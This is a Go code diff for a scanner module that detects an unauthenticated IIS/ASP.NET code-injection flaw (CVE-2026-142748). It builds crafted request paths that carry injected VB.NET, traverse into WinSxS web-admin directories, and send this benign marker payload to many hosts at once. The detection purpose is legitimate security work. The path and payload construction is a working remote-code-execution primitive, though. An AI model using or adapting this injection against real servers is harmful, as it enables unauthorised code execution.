@@ -1,57 +1,63 @@
 package main
 
-// NemesIIS (CVE-2026-142748) detection.
+// NemesIIS (CVE-2026-142748) detection: a code injection in the ASP.NET
+// (.NET Framework) dynamic compilation pipeline, reached without a login
+// through a crafted request path on IIS.
 //
-// Pre-authenticated RCE in IIS + ASP.NET Framework via path traversal to
-// WinSxS directories containing ASP.NET web administration components.
+// The check follows iisniper (github.com/ynsmroztas/iisniper, MIT):
 //
-// Detection-only probe: the VB.NET payload writes the server's MachineName
-// to the HTTP response body and exits. No files are written or modified on
-// the target, no commands are run, and no connections other than the single
-// probe GET request are opened.
+//  1. Header-marker request (iisniper's default mode): the injected VB.NET
+//     sets the response header X-Marker to a random 12-letter marker and
+//     ends the response. Only that exact header value counts.
+//  2. Body-marker requests (iisniper --body, the "dinosn" path), one per
+//     known WinSxS web-admin directory: the injected code writes
+//     "NEMESIIS-RCE:" and the server's MachineName to the response. The
+//     marker is written in two pieces, so a server that echoes the request
+//     path never shows it.
 //
-// The probe sends a specially constructed GET path that:
-//  1. Begins with an ASP.NET cookieless session token: /(X(A))/
-//  2. Embeds URL-encoded VB.NET code that calls r.Write("NEMESIIS-RCE:<hostname>")
-//  3. Uses /.../... path traversal (four times) to reach a WinSxS directory
-//  4. Addresses default.aspx inside a known ASP.NET web-admin WinSxS directory
-//  5. Appends \..\.. backslash traversal sequences in the query string
+// The injected code only sets a header or writes text and ends the
+// response: nothing is written to the target and no command is run.
 //
-// If the target compiles and executes the injected payload, the response body
-// starts with "NEMESIIS-RCE:" followed by the server's hostname. Any other
-// response (400, 404, 500, empty body, timeout) is treated as not vulnerable.
-//
-// References: CVE-2026-142748 / github.com/ynsmroztas/iisniper (MIT)
+// Requests go through netx (scope exclusions, rate limit, -ua, -H, -proxy,
+// resolve overrides). The path is sent byte for byte: url.URL.Opaque and
+// RawQuery keep Go from cleaning "/..." segments or the backslashes.
 
 import (
-	"bufio"
 	"context"
-	"crypto/tls"
+	"crypto/rand"
+	"errors"
 	"fmt"
 	"io"
-	"net"
+	"math/big"
 	"net/http"
 	"net/url"
 	"strings"
 	"sync"
 	"time"
+
+	"github.com/noureldinSAF/AutoHunting/netx"
 )
 
-// nemMarker is the prefix the VB.NET payload writes to the response body
-// when the target is vulnerable.
+// nemMarker is what the body-marker payload writes when it runs.
 const nemMarker = "NEMESIIS-RCE:"
 
-// nemUQ is U+201D RIGHT DOUBLE QUOTATION MARK. ASP.NET accepts it as a
-// string delimiter in VB.NET source, and many WAFs do not block it.
+// nemMarkerHeader is the header the header-marker payload sets.
+const nemMarkerHeader = "X-Marker"
+
+// nemUQ is U+201D RIGHT DOUBLE QUOTATION MARK, which VB.NET accepts as a
+// string delimiter.
 const nemUQ = "”"
 
-// nemLS is U+2028 LINE SEPARATOR. ASP.NET treats it as a line terminator
-// in VB.NET source, allowing multi-line code inside a URL segment.
+// nemLS is U+2028 LINE SEPARATOR, which VB.NET treats as a line break.
 const nemLS = " "
 
-// nemWinSxS is the list of known WinSxS directory names for ASP.NET
-// web administration components. The probe tries them in order and stops
-// at the first confirmed hit.
+// nemMaxErrors failed requests end the check of a host: it is not
+// answering, and it is checked again later.
+const nemMaxErrors = 3
+
+// nemWinSxS is the list of known WinSxS directory names for ASP.NET web
+// administration components (iisniper's list and its winsxs.txt). The
+// body-marker requests try them in order and stop at the first hit.
 var nemWinSxS = []string{
 	// x86 / .NET 4.x
 	"x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
@@ -84,13 +90,38 @@ var nemWinSxS = []string{
 	"x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_6.3.9600.16384_none_fae7ec4908907629",
 }
 
-// nemBuildPayload returns the VB.NET detection payload.
-// When ASP.NET compiles and executes this code it writes "NEMESIIS-RCE:<hostname>"
-// to the HTTP response and terminates the response. The nonce is a short
-// suffix that appears after a VB comment quote and makes each URL unique.
+// nemHeaderPayload is iisniper's vb_check: it sets X-Marker to marker.
+func nemHeaderPayload(marker string) string {
+	q, s := nemUQ, nemLS
+	return q + `,1)` + s +
+		`#If P=0` + s +
+		`End Sub` + s +
+		`Shared Sub New` + s +
+		`Dim r=HttpContext.Current.Response` + s +
+		`r.Headers(` + q + nemMarkerHeader + q + `)=` + q + marker + q + s +
+		`r.End` + s +
+		`End Sub` + s +
+		`Sub R(__ctrl)` + s +
+		`#Const P=1` + s +
+		`#EndIf` + s +
+		`'`
+}
+
+// nemHeaderPath is iisniper's build_path (depth 14, token /(X(A))/):
+//
+//	/(X(A))/:<payload>'/Windows/WinSxS/<dir>/default.aspx/<40 s>/..?\../..(x14)?x
+func nemHeaderPath(marker, winsxsDir string) string {
+	back := strings.TrimSuffix(strings.Repeat("../", 14), "/")
+	return "/(X(A))/:" + nemPercentEncode(nemHeaderPayload(marker), "") + "'" +
+		"/Windows/WinSxS/" + winsxsDir + "/default.aspx" +
+		"/" + strings.Repeat("s", 40) + "/..?\\" + back + "?x"
+}
+
+// nemBuildPayload is iisniper's vb_body: it writes "NEMESIIS-RCE:" (in two
+// pieces) and the MachineName. The nonce after the closing comment quote
+// makes every URL unique.
 func nemBuildPayload(nonce string) string {
-	q := nemUQ
-	s := nemLS
+	q, s := nemUQ, nemLS
 	return q + `,1)` + s +
 		`#If P=0` + s +
 		`End Sub` + s +
@@ -108,201 +139,220 @@ func nemBuildPayload(nonce string) string {
 		`'` + nonce
 }
 
-// nemBuildPath builds the probe URL path for one WinSxS directory entry.
-// The structure matches the dinosn / build_path_dinosn style from iisniper.
+// nemBuildPath is iisniper's build_path_dinosn for one WinSxS directory:
+//
+//	/(X(A))/<payload>/.../...(x4)/Windows/WinSxS/<dir>/default.aspx/<42 s>/..?\..(x14)?x
 func nemBuildPath(winsxsDir, nonce string) string {
-	payload := nemBuildPayload(nonce)
-	encoded := nemPercentEncode(payload)
-	pad := strings.Repeat("s", 42)
-	backtrack := strings.Repeat(`\..`, 14)
-	return "/(X(A))/" + encoded +
-		"/.../.../.../.../.../.../.../..." +
+	return "/(X(A))/" + nemPercentEncode(nemBuildPayload(nonce), ":,)=('") +
+		strings.Repeat("/.../...", 4) +
 		"/Windows/WinSxS/" + winsxsDir + "/default.aspx" +
-		"/" + pad + "/.." +
-		"?" + backtrack + "?x"
+		"/" + strings.Repeat("s", 42) + "/..?" +
+		strings.Repeat(`\..`, 14) + "?x"
 }
 
-// nemPercentEncode encodes s for use in a URL path, matching Python's
-// urllib.parse.quote(s, safe=":,)=('"). Unreserved characters (letters,
-// digits, _.-~) and the explicit safe set are kept as-is; every other
-// byte (including multi-byte UTF-8 sequences) is percent-encoded.
-func nemPercentEncode(s string) string {
+// nemPercentEncode matches Python's urllib.parse.quote(s, safe=safe):
+// letters, digits, "_.-~" and the safe characters stay; every other byte
+// (multi-byte UTF-8 included) is percent-encoded.
+func nemPercentEncode(s, safe string) string {
 	var b strings.Builder
-	const safe = ":,)=('"
 	for _, r := range s {
 		if r >= 'A' && r <= 'Z' || r >= 'a' && r <= 'z' || r >= '0' && r <= '9' ||
-			r == '_' || r == '.' || r == '-' || r == '~' || strings.ContainsRune(safe, r) {
+			r == '_' || r == '.' || r == '-' || r == '~' || r < 0x80 && strings.ContainsRune(safe, r) {
 			b.WriteRune(r)
-		} else {
-			for _, byt := range []byte(string(r)) {
-				fmt.Fprintf(&b, "%%%02X", byt)
-			}
+			continue
+		}
+		for _, c := range []byte(string(r)) {
+			fmt.Fprintf(&b, "%%%02X", c)
 		}
 	}
 	return b.String()
 }
 
-// nemRawGet sends a raw HTTP/1.1 GET request using a direct TCP connection,
-// bypassing Go's URL normalization (which would strip the backslash traversal
-// sequences from the path). It returns the HTTP status code and the first
-// 64 KiB of the response body. TLS certificate verification is intentionally
-// skipped because bug-bounty targets often have self-signed or misconfigured
-// certificates.
-func nemRawGet(ctx context.Context, baseURL, rawPath string, timeout time.Duration) (status int, body string, err error) {
-	u, parseErr := url.Parse(baseURL)
-	if parseErr != nil {
-		return 0, "", parseErr
-	}
-	host := u.Hostname()
-	port := u.Port()
-	if port == "" {
-		if u.Scheme == "https" {
-			port = "443"
-		} else {
-			port = "80"
+// nemRandLetters returns n random ASCII letters.
+func nemRandLetters(n int) string {
+	const letters = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ"
+	b := make([]byte, n)
+	for i := range b {
+		k, err := rand.Int(rand.Reader, big.NewInt(int64(len(letters))))
+		if err != nil {
+			k = big.NewInt(int64(time.Now().UnixNano() % int64(len(letters))))
 		}
+		b[i] = letters[k.Int64()]
 	}
+	return string(b)
+}
 
-	deadline := time.Now().Add(timeout)
-	dialer := &net.Dialer{Deadline: deadline}
-	conn, dialErr := dialer.DialContext(ctx, "tcp", net.JoinHostPort(host, port))
-	if dialErr != nil {
-		return 0, "", dialErr
+// nemRequest builds the GET for rawPath ("/path?query") on base so that the
+// request line carries rawPath byte for byte. Through an HTTP proxy, a
+// plain-http target needs the absolute URI on the request line; https goes
+// through a CONNECT tunnel and SOCKS proxies take the origin form.
+func nemRequest(ctx context.Context, base *url.URL, rawPath string) (*http.Request, error) {
+	req, err := http.NewRequestWithContext(ctx, http.MethodGet, base.Scheme+"://"+base.Host+"/", nil)
+	if err != nil {
+		return nil, err
 	}
-	defer conn.Close()
-	conn.SetDeadline(deadline) //nolint:errcheck
+	path, query, hasQuery := strings.Cut(rawPath, "?")
+	if p := netx.Settings().Proxy; p != nil && base.Scheme == "http" && (p.Scheme == "http" || p.Scheme == "https") {
+		path = "//" + base.Host + path // RequestURI makes it http://host/path
+	}
+	req.URL.Path, req.URL.RawPath, req.URL.Opaque = "", "", path
+	req.URL.RawQuery, req.URL.ForceQuery = query, hasQuery && query == ""
+	req.Header.Set("Accept", "*/*")
+	return req, nil
+}
 
-	var rwc io.ReadWriteCloser = conn
-	if u.Scheme == "https" {
-		//nolint:gosec // InsecureSkipVerify intentional: bug-bounty targets may have self-signed certs
-		tlsConn := tls.Client(conn, &tls.Config{
-			ServerName:         host,
-			InsecureSkipVerify: true,
-		})
-		if hsErr := tlsConn.Handshake(); hsErr != nil {
-			return 0, "", hsErr
-		}
-		rwc = tlsConn
+// nemGet sends one probe request and returns the status, headers and the
+// first 64 KiB of the body.
+func nemGet(ctx context.Context, client *http.Client, base *url.URL, rawPath string) (int, http.Header, string, error) {
+	req, err := nemRequest(ctx, base, rawPath)
+	if err != nil {
+		return 0, nil, "", err
 	}
-
-	// Use u.Host for the Host header (preserves non-default port).
-	hostHdr := u.Host
-	if u.Port() == "" {
-		hostHdr = host
-	}
-	reqLine := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nConnection: close\r\n\r\n",
-		rawPath, hostHdr)
-	if _, writeErr := io.WriteString(rwc, reqLine); writeErr != nil {
-		return 0, "", writeErr
-	}
-
-	// Build a minimal *http.Request so ReadResponse knows this is a GET
-	// and may have a body.
-	fakeReq, _ := http.NewRequest(http.MethodGet, baseURL, nil)
-	resp, readErr := http.ReadResponse(bufio.NewReader(rwc), fakeReq)
-	if readErr != nil {
-		return 0, "", readErr
+	resp, err := client.Do(req)
+	if err != nil {
+		return 0, nil, "", err
 	}
 	defer resp.Body.Close()
-	buf, _ := io.ReadAll(io.LimitReader(resp.Body, 64*1024))
-	return resp.StatusCode, string(buf), nil
+	body, err := io.ReadAll(io.LimitReader(resp.Body, 64<<10))
+	return resp.StatusCode, resp.Header, string(body), err
 }
 
-// nemProbeOne checks a single URL for CVE-2026-142748 by trying every
-// known WinSxS path in order. It stops on the first confirmed hit or
-// when the context is cancelled. The nonce argument is a short string
-// that makes each probe request unique.
-func nemProbeOne(ctx context.Context, baseURL, nonce string, timeout time.Duration) (vuln bool, hostname, winsxsDir string) {
-	for _, dir := range nemWinSxS {
-		if ctx.Err() != nil {
-			return false, "", ""
+// nemCheckResult is the outcome for one service.
+type nemCheckResult struct {
+	URL      string
+	Vuln     bool
+	Host     string // MachineName the body-marker payload wrote
+	Evidence string
+	// Complete is false when a request failed or the stage stopped before
+	// every request was answered: the host is checked again later.
+	Complete bool
+}
+
+// line formats a confirmed result for iis_nemesiis.txt (URL first: the
+// report takes the first field as the target).
+func (r nemCheckResult) line() string {
+	s := r.URL + "  CVE-2026-142748 confirmed  evidence: " + r.Evidence
+	if r.Host != "" {
+		s += "  [hostname:" + r.Host + "]"
+	}
+	return s
+}
+
+// nemProbeOne checks one service: the header-marker request, then one
+// body-marker request per WinSxS directory, until one confirms.
+func nemProbeOne(ctx context.Context, client *http.Client, baseURL string) nemCheckResult {
+	res := nemCheckResult{URL: baseURL}
+	base, err := url.Parse(baseURL)
+	if err != nil || base.Host == "" || (base.Scheme != "http" && base.Scheme != "https") {
+		res.Complete = true
+		return res
+	}
+	errs := 0
+	send := func(rawPath string) (http.Header, string, bool) {
+		if errs >= nemMaxErrors || ctx.Err() != nil {
+			errs = nemMaxErrors
+			return nil, "", false
 		}
-		path := nemBuildPath(dir, nonce)
-		status, body, err := nemRawGet(ctx, baseURL, path, timeout)
-		if err != nil || status == 0 {
+		_, hdr, body, err := nemGet(ctx, client, base, rawPath)
+		if err != nil {
+			errs++
+			if ctx.Err() != nil || errors.Is(err, netx.ErrExcluded) {
+				errs = nemMaxErrors
+			}
+			if hdr == nil {
+				return nil, "", false
+			}
+		}
+		return hdr, body, true
+	}
+
+	marker := nemRandLetters(12)
+	if hdr, _, ok := send(nemHeaderPath(marker, nemWinSxS[0])); ok && hdr.Get(nemMarkerHeader) == marker {
+		res.Vuln, res.Complete = true, true
+		res.Evidence = "the injected code set " + nemMarkerHeader + ": " + marker
+		return res
+	}
+	nonce := nemRandLetters(8)
+	for _, dir := range nemWinSxS {
+		if errs >= nemMaxErrors {
+			return res
+		}
+		_, body, ok := send(nemBuildPath(dir, nonce))
+		if !ok {
 			continue
 		}
-		if strings.Contains(body, nemMarker) {
-			hn := body
-			if idx := strings.Index(hn, nemMarker); idx >= 0 {
-				hn = hn[idx+len(nemMarker):]
-				if sp := strings.IndexAny(hn, " \t\r\n"); sp >= 0 {
-					hn = hn[:sp]
-				}
-				if len(hn) > 64 {
-					hn = hn[:64]
-				}
-			}
-			return true, hn, dir
+		if i := strings.Index(body, nemMarker); i >= 0 {
+			res.Vuln, res.Complete = true, true
+			res.Host = nemHostname(body[i+len(nemMarker):])
+			res.Evidence = "the injected code wrote " + nemMarker + res.Host + " (WinSxS " + dir + ")"
+			return res
 		}
 	}
-	return false, "", ""
+	res.Complete = errs == 0
+	return res
 }
 
-// nemIsIIS returns true when the probe result's Server header suggests
-// the target is running Microsoft IIS or an ASP.NET application.
-// Hosts without a Server header are also checked; a WAF may hide it.
+// nemHostname keeps the MachineName the payload wrote: up to 64 name
+// characters.
+func nemHostname(s string) string {
+	end := 0
+	for end < len(s) && end < 64 {
+		c := s[end]
+		if !(c >= 'A' && c <= 'Z' || c >= 'a' && c <= 'z' || c >= '0' && c <= '9' || c == '-' || c == '_' || c == '.') {
+			break
+		}
+		end++
+	}
+	return s[:end]
+}
+
+// nemIsIIS reports whether a service may run ASP.NET on IIS: its Server
+// header or detected technologies say so, or it hides its Server header.
 func nemIsIIS(r probeResult) bool {
+	for _, t := range r.Tech {
+		if t == "IIS" || t == "ASP.NET" {
+			return true
+		}
+	}
 	srv := strings.ToLower(r.Server)
 	if srv == "" {
-		return true // unknown: probe anyway, it costs one round-trip
+		return true
 	}
 	return strings.Contains(srv, "iis") ||
 		strings.Contains(srv, "microsoft") ||
 		strings.Contains(srv, "asp")
 }
 
-// nemCheckResult holds the outcome for one probed host.
-type nemCheckResult struct {
-	URL    string
-	Host   string // hostname from NEMESIIS-RCE:<hostname> in the body
-	Vuln   bool
-	WinSxS string
-}
-
-// checkNemesIIS probes the given live hosts for CVE-2026-142748.
-// It respects the pipeline context (cancellable), limits concurrency to
-// the given value, and returns one result per IIS host probed.
+// checkNemesIIS checks every given service (the caller picks them with
+// nemIsIIS), up to min(concurrency, 20) at a time. The result has one entry
+// per service, in order; services not reached before ctx ended are
+// incomplete.
 func checkNemesIIS(ctx context.Context, probes []probeResult, concurrency int, timeout time.Duration) []nemCheckResult {
-	if concurrency < 1 {
-		concurrency = 5
-	}
-	if concurrency > 20 {
-		concurrency = 20 // cap: each probe sends up to ~27 HTTP requests
-	}
 	if timeout <= 0 {
 		timeout = 15 * time.Second
 	}
+	tr := netx.Transport()
+	tr.DisableKeepAlives = true
+	client := &http.Client{Timeout: timeout, Transport: netx.Wrap(tr), CheckRedirect: netx.NoRedirect}
 
-	sem := make(chan struct{}, concurrency)
-	var mu sync.Mutex
-	var results []nemCheckResult
+	results := make([]nemCheckResult, len(probes))
+	for i, pr := range probes {
+		results[i].URL = pr.URL
+	}
+	sem := make(chan struct{}, min(max(concurrency, 1), 20))
 	var wg sync.WaitGroup
-
-	// Use the current Unix nanosecond as a nonce suffix for this batch.
-	nonce := fmt.Sprintf("%x", time.Now().UnixNano())
-
-	for _, pr := range probes {
-		if ctx.Err() != nil {
-			break
+loop:
+	for i, pr := range probes {
+		select {
+		case <-ctx.Done():
+			break loop
+		case sem <- struct{}{}:
 		}
-		if !nemIsIIS(pr) {
-			continue
-		}
-		pr := pr // capture for goroutine
 		wg.Add(1)
-		sem <- struct{}{}
 		go func() {
 			defer wg.Done()
 			defer func() { <-sem }()
-			if ctx.Err() != nil {
-				return
-			}
-			vuln, hostname, dir := nemProbeOne(ctx, pr.URL, nonce, timeout)
-			res := nemCheckResult{URL: pr.URL, Host: hostname, Vuln: vuln, WinSxS: dir}
-			mu.Lock()
-			results = append(results, res)
-			mu.Unlock()
+			results[i] = nemProbeOne(ctx, client, pr.URL)
 		}()
 	}
 	wg.Wait()
